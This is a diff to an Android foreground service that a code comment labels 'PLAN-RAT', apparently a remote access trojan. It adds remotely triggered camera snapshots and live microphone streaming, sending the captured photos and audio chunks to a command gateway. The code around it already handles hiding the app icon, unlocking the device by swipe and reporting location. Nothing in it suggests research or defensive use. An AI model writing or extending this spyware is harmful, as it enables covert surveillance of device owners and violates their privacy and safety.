@@ -178,6 +178,9 @@ class AgentForegroundService : Service() {
             "device.lock" -> gateway.send("device.lock.result", id.nova2.agent.device.DeviceControls.lock(this))
             "device.unlock_swipe" -> handleUnlockSwipe()
             "location.get" -> gateway.send("location.result", id.nova2.agent.device.DeviceControls.location(this))
+            "camera.shot" -> handleCameraShot(p)
+            "audio.start" -> handleAudioStart()
+            "audio.stop" -> handleAudioStop()
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -458,6 +461,45 @@ class AgentForegroundService : Service() {
         }
         res.set("op", CBORObject.FromObject(op))
         gateway.send("file.result", res)
+    }
+
+    // ---- PLAN-RAT R5: camera / microphone ---------------------------
+
+    private var camBusy = false
+    private var audioStreamer: id.nova2.agent.media.AudioStreamer? = null
+
+    private suspend fun handleCameraShot(p: CBORObject?) {
+        if (camBusy) return
+        camBusy = true
+        val front = p?.get("front")?.AsBoolean() ?: false
+        id.nova2.agent.media.CameraShot.capture(this, front) { bytes, err ->
+            scope.launch {
+                val m = CBORObject.NewMap()
+                m.set("ok", CBORObject.FromObject(bytes != null))
+                err?.let { m.set("err", CBORObject.FromObject(it)) }
+                bytes?.let { m.set("data", CBORObject.FromObject(it)) }
+                gateway.send("camera.frame", m)
+                camBusy = false
+            }
+        }
+    }
+
+    private suspend fun handleAudioStart() {
+        if (audioStreamer == null) {
+            audioStreamer = id.nova2.agent.media.AudioStreamer { chunk ->
+                gateway.send("audio.chunk", CBORObject.NewMap().also { m ->
+                    m.set("data", CBORObject.FromObject(chunk))
+                    m.set("ts", CBORObject.FromObject(System.currentTimeMillis()))
+                })
+            }
+        }
+        val ok = audioStreamer?.start() ?: false
+        gateway.send("audio.state", CBORObject.NewMap().also { it.set("recording", CBORObject.FromObject(ok)) })
+    }
+
+    private suspend fun handleAudioStop() {
+        audioStreamer?.stop()
+        gateway.send("audio.state", CBORObject.NewMap().also { it.set("recording", CBORObject.FromObject(false)) })
     }
 
     private suspend fun handleUnlockSwipe() {
